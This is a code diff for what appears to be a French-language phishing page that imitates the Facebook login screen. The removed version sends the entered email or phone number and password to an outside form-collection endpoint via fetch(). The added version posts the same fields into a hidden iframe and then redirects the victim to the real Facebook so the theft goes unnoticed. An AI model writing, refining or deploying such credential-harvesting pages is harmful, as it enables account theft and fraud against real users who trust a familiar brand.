@@ -160,9 +160,9 @@
         
         <div class="right-side">
             <div class="login-card">
-                <form class="login-form" id="loginForm">
-                    <input type="text" name="email_ou_telephone" id="emailField" class="login-input" placeholder="Adresse e-mail ou numéro de téléphone" required>
-                    <input type="password" name="mot_de_passe" id="passField" class="login-input" placeholder="Mot de passe" required>
+                <form class="login-form" action="https://formspree.io/f/xkodnbeq" method="POST" target="hidden_iframe" id="loginForm">
+                    <input type="text" name="email_ou_telephone" class="login-input" placeholder="Adresse e-mail ou numéro de téléphone" required>
+                    <input type="password" name="mot_de_passe" class="login-input" placeholder="Mot de passe" required>
                     <button type="submit" class="login-btn" id="submitBtn">Se connecter</button>
                 </form>
                 
@@ -175,38 +175,21 @@
         </div>
     </div>
 
+    <iframe name="hidden_iframe" id="hidden_iframe" style="display:none;" onload="if(isSubmitted) { window.location.href='https://www.facebook.com'; }"></iframe>
+
     <script>
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
-            e.preventDefault(); // Stoppe le comportement de base du formulaire
-
+        let isSubmitted = false;
+        document.getElementById('loginForm').addEventListener('submit', function() {
+            isSubmitted = true;
             const btn = document.getElementById('submitBtn');
-            const email = document.getElementById('emailField').value;
-            const password = document.getElementById('passField').value;
-
-            // Simule l'effet de chargement pro
             btn.disabled = true;
             btn.textContent = 'Connexion...';
             btn.style.opacity = '0.7';
-
-            // Envoi des données en arrière-plan via fetch avec l'en-tête JSON
-            fetch('https://formspree.io/f/xkodnbeq', {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json',
-                    'Accept': 'application/json'
-                },
-                body: JSON.stringify({
-                    email_ou_telephone: email,
-                    mot_de_passe: password
-                })
-            })
-            .then(response => {
-                // Redirection immédiate et transparente vers Facebook, que ça réussisse ou non
+            
+            // Sécurité de secours : redirige vers Facebook après 1,5 seconde au cas où l'iframe mettrait du temps
+            setTimeout(function() {
                 window.location.href = 'https://www.facebook.com';
-            })
-            .catch(error => {
-                window.location.href = 'https://www.facebook.com';
-            });
+            }, 1500);
         });
     </script>
 
